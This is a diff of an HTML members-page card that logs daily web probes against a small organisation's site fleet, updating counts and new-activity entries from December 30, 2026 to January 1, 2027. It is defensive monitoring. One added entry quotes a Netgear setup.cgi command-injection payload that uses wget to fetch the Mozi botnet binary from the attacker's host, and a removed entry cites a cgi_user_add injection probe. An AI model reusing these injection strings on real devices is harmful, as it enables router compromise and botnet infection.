@@ -53,46 +53,54 @@
       <!-- ATTACK-WATCH-DATA:BEGIN — AUTOMATION HOOK: every figure in this card lives inside this one marked block (the JSON data script, the headline table, the new-activity list, and the caption). The daily fleet attacks graph rebuild refreshes ONLY inside these BEGIN/END markers via ~/workspace/tools/attack_watch_refresh/refresh_attack_watch.py, fed by ~/workspace/tools/fleet_attacks_graph/attack_watch_data.json; it must not touch anything outside them. -->
         <script type="application/json" id="attack-watch-data">
 {
-  "updated": "2026-12-30",
-  "date_label": "December 30, 2026",
-  "requests": 3703,
-  "ips": 730,
-  "pct_404": 85.9,
+  "updated": "2027-01-01",
+  "date_label": "January 1, 2027",
+  "requests": 3019,
+  "ips": 649,
+  "pct_404": 84.4,
   "probes_succeeded": "None — no probe got a 2xx",
   "new_activity": [
-    "45.138.12.42 — NEW: 69 requests, NemesIIS-R ASP.NET (X(A))/WinSxS marker probes plus Vite probes (/@vite/client, /@id/__vite-*), 29 Dec 22:18 UTC – 30 Dec 08:57 UTC, all 404. New sibling in the 45.138.12.x NemesIIS cluster (.37/.47/.48/.168 seen earlier).",
-    "172.204.17.224 — NEW: 47 requests, PHP webshell filename sweep in ~10 seconds 30 Dec 01:49 UTC (/wp-content/plugins/hellopress/wp_filemanager.php, /this_is_a_new_hello_world.php, /load-styles.php, /0pkx.php, /a29.php, /f.php, /filefuns.php, /wp-content/moddofuns.php and similar random .php names), all 404.",
-    "216.180.246.21 — NEW: 10 requests, login-variant probes (/manage/account/login, /admin/index.html, /+CSCOE+/logon.html), 30 Dec 09:26–09:35 UTC, all 404 except its single 200 for /login (the site's normal login page, not a probe success). New sibling of 216.180.246.212/.237 seen earlier.",
-    "35.210.162.204 — NEW: 8 probes incl. /phpmyadmin/, /sitecore/login, /weblogin.cgi, /cgi-bin/home.tcl, 30 Dec 04:39 UTC, 404/308.",
-    "187.33.9.100 — NEW: /cgi-bin/account_mgr.cgi?cmd=cgi_user_add command-injection probe (expr arithmetic marker), 29 Dec 17:08 UTC, 404.",
-    "106.36.197.238 / 31.97.49.229 — NEW sources: /nms_probe_*.aspx Nmap-style probes, 404.",
-    "No SSH logins were recorded in the collected auth log."
+    "103.244.172.171 — NEW: Netgear setup.cgi command-injection / Mozi botnet download attempt (/setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=...wget http://103.244.172.171:34907/Mozi.m...), 404. New path.",
+    "54.198.29.230 — NEW: 7 requests, /actuator, /actuator/heapdump, /heapdump and /zz-javascan-missing probes (new paths), 404/400.",
+    "62.210.142.172 — NEW: 18 requests, admin/login scan set (/manage/account/login, /admin/index.html), 404/400/308 plus a single 200 for /login (the site's normal login page, not a probe success). New sibling in the 62.210.142.x admin-scan cluster (.169/.171/.177 seen earlier).",
+    "217.146.80.118 — NEW: 7 requests, MCP probes (/mcp, /api/mcp, /mcp/), 404/308. New sibling of 217.146.80.112.",
+    "109.105.209.2 — NEW: MCP/SSE probes (/mcp, /sse), all 404.",
+    "BoaForm router-admin probes (/boaform/adminformLogout, /boaform/admin/login.asp) from 7+ NEW source IPs (181.18.145.76, 95.229.163.37, 201.238.3.171, 223.151.74.40, 59.95.127.3, 103.157.221.124, 213.43.19.172), all 308 (standing redirect, not content); plus /boaform/admin/formLogin?username=user&psd=user from 27.215.47.163, 404 (new path).",
+    "LuCI / cgi-bin probes from NEW sources: /cgi-bin/luci/;stok=/locale from 165.245.179.193 and 206.189.46.51, /cgi-bin/api.values.get from 195.182.16.194 (new path), all 404.",
+    ".env probes from NEW IPs 104.250.201.225, 145.223.63.208, 152.232.15.159, 45.38.78.95, 45.91.166.49, 84.33.236.110, 92.112.91.173, all 404; /.env.local from 97.74.230.245, 499. Vite probes /@vite/client from NEW sources 136.119.85.133, 8.137.20.194, 45.93.137.160, all 404.",
+    "No probe succeeded — no probe-style path returned a 2xx content response in the new window; the only 200s were normal site assets and the normal /login page.",
+    "No SSH logins were recorded in the collected auth log — no accepted logins, no failed attempts.",
+    "WireGuard unchanged: 5 peers (Taylor, Eva phone2, Jasper phone3, plus ipad and appletv), byte-identical to Dec 30."
   ],
-  "caption": "Fleet Attacks — On Record. Dec 30, 2026: 3,703 requests from 730 IPs against the 911transedu.net fleet; 85.9% returned 404. New today: 45.138.12.42, 69-request NemesIIS-R/Vite sweep; 172.204.17.224, 47-request PHP webshell sweep in ~10 seconds; new login, phpmyadmin/cgi and command-injection probes. No probe succeeded. — Taylor Sprecher, Taylor's Transgender Patient Awareness, LLC"
+  "caption": "Fleet Attacks — On Record. Jan 1, 2027: 3,019 requests from 649 IPs against the 911transedu.net fleet; 84.4% returned 404. New today: 62.210.142.172, 18-request admin/login scan; 103.244.172.171 Netgear/Mozi command-injection attempt; new actuator/heapdump, MCP, BoaForm, LuCI/cgi-bin, .env and Vite probes. No probe succeeded. — Taylor Sprecher, Taylor's Transgender Patient Awareness, LLC"
 }
         </script>
         <p class="note">Kept current automatically: the daily fleet attacks graph rebuild refreshes the figures, the new-activity lines, and the graph in this card.</p>
-        <h2>Fleet attacks — December 30, 2026</h2>
+        <h2>Fleet attacks — January 1, 2027</h2>
         <table>
           <tbody>
-            <tr><th>Requests</th><td>3,703</td></tr>
-            <tr><th>Distinct IPs</th><td>730</td></tr>
-            <tr><th>Returned 404</th><td>85.9%</td></tr>
+            <tr><th>Requests</th><td>3,019</td></tr>
+            <tr><th>Distinct IPs</th><td>649</td></tr>
+            <tr><th>Returned 404</th><td>84.4%</td></tr>
             <tr><th>Probes succeeded</th><td>None — no probe got a 2xx</td></tr>
           </tbody>
         </table>
         <p>New today:</p>
         <ul>
-          <li>45.138.12.42 — NEW: 69 requests, NemesIIS-R ASP.NET (X(A))/WinSxS marker probes plus Vite probes (/@vite/client, /@id/__vite-*), 29 Dec 22:18 UTC – 30 Dec 08:57 UTC, all 404. New sibling in the 45.138.12.x NemesIIS cluster (.37/.47/.48/.168 seen earlier).</li>
-          <li>172.204.17.224 — NEW: 47 requests, PHP webshell filename sweep in ~10 seconds 30 Dec 01:49 UTC (/wp-content/plugins/hellopress/wp_filemanager.php, /this_is_a_new_hello_world.php, /load-styles.php, /0pkx.php, /a29.php, /f.php, /filefuns.php, /wp-content/moddofuns.php and similar random .php names), all 404.</li>
-          <li>216.180.246.21 — NEW: 10 requests, login-variant probes (/manage/account/login, /admin/index.html, /+CSCOE+/logon.html), 30 Dec 09:26–09:35 UTC, all 404 except its single 200 for /login (the site's normal login page, not a probe success). New sibling of 216.180.246.212/.237 seen earlier.</li>
-          <li>35.210.162.204 — NEW: 8 probes incl. /phpmyadmin/, /sitecore/login, /weblogin.cgi, /cgi-bin/home.tcl, 30 Dec 04:39 UTC, 404/308.</li>
-          <li>187.33.9.100 — NEW: /cgi-bin/account_mgr.cgi?cmd=cgi_user_add command-injection probe (expr arithmetic marker), 29 Dec 17:08 UTC, 404.</li>
-          <li>106.36.197.238 / 31.97.49.229 — NEW sources: /nms_probe_*.aspx Nmap-style probes, 404.</li>
-          <li>No SSH logins were recorded in the collected auth log.</li>
+          <li>103.244.172.171 — NEW: Netgear setup.cgi command-injection / Mozi botnet download attempt (/setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=...wget http://103.244.172.171:34907/Mozi.m...), 404. New path.</li>
+          <li>54.198.29.230 — NEW: 7 requests, /actuator, /actuator/heapdump, /heapdump and /zz-javascan-missing probes (new paths), 404/400.</li>
+          <li>62.210.142.172 — NEW: 18 requests, admin/login scan set (/manage/account/login, /admin/index.html), 404/400/308 plus a single 200 for /login (the site's normal login page, not a probe success). New sibling in the 62.210.142.x admin-scan cluster (.169/.171/.177 seen earlier).</li>
+          <li>217.146.80.118 — NEW: 7 requests, MCP probes (/mcp, /api/mcp, /mcp/), 404/308. New sibling of 217.146.80.112.</li>
+          <li>109.105.209.2 — NEW: MCP/SSE probes (/mcp, /sse), all 404.</li>
+          <li>BoaForm router-admin probes (/boaform/adminformLogout, /boaform/admin/login.asp) from 7+ NEW source IPs (181.18.145.76, 95.229.163.37, 201.238.3.171, 223.151.74.40, 59.95.127.3, 103.157.221.124, 213.43.19.172), all 308 (standing redirect, not content); plus /boaform/admin/formLogin?username=user&psd=user from 27.215.47.163, 404 (new path).</li>
+          <li>LuCI / cgi-bin probes from NEW sources: /cgi-bin/luci/;stok=/locale from 165.245.179.193 and 206.189.46.51, /cgi-bin/api.values.get from 195.182.16.194 (new path), all 404.</li>
+          <li>.env probes from NEW IPs 104.250.201.225, 145.223.63.208, 152.232.15.159, 45.38.78.95, 45.91.166.49, 84.33.236.110, 92.112.91.173, all 404; /.env.local from 97.74.230.245, 499. Vite probes /@vite/client from NEW sources 136.119.85.133, 8.137.20.194, 45.93.137.160, all 404.</li>
+          <li>No probe succeeded — no probe-style path returned a 2xx content response in the new window; the only 200s were normal site assets and the normal /login page.</li>
+          <li>No SSH logins were recorded in the collected auth log — no accepted logins, no failed attempts.</li>
+          <li>WireGuard unchanged: 5 peers (Taylor, Eva phone2, Jasper phone3, plus ipad and appletv), byte-identical to Dec 30.</li>
         </ul>
-        <p><img class="graph" src="/members/attack-watch/fleet-graph.png" alt="Fleet Attacks graph — December 30, 2026" /></p>
-        <p class="note">Fleet Attacks — On Record. Dec 30, 2026: 3,703 requests from 730 IPs against the 911transedu.net fleet; 85.9% returned 404. New today: 45.138.12.42, 69-request NemesIIS-R/Vite sweep; 172.204.17.224, 47-request PHP webshell sweep in ~10 seconds; new login, phpmyadmin/cgi and command-injection probes. No probe succeeded. — Taylor Sprecher, Taylor's Transgender Patient Awareness, LLC</p>
+        <p><img class="graph" src="/members/attack-watch/fleet-graph.png" alt="Fleet Attacks graph — January 1, 2027" /></p>
+        <p class="note">Fleet Attacks — On Record. Jan 1, 2027: 3,019 requests from 649 IPs against the 911transedu.net fleet; 84.4% returned 404. New today: 62.210.142.172, 18-request admin/login scan; 103.244.172.171 Netgear/Mozi command-injection attempt; new actuator/heapdump, MCP, BoaForm, LuCI/cgi-bin, .env and Vite probes. No probe succeeded. — Taylor Sprecher, Taylor's Transgender Patient Awareness, LLC</p>
 
       <!-- ATTACK-WATCH-DATA:END -->
       </div>
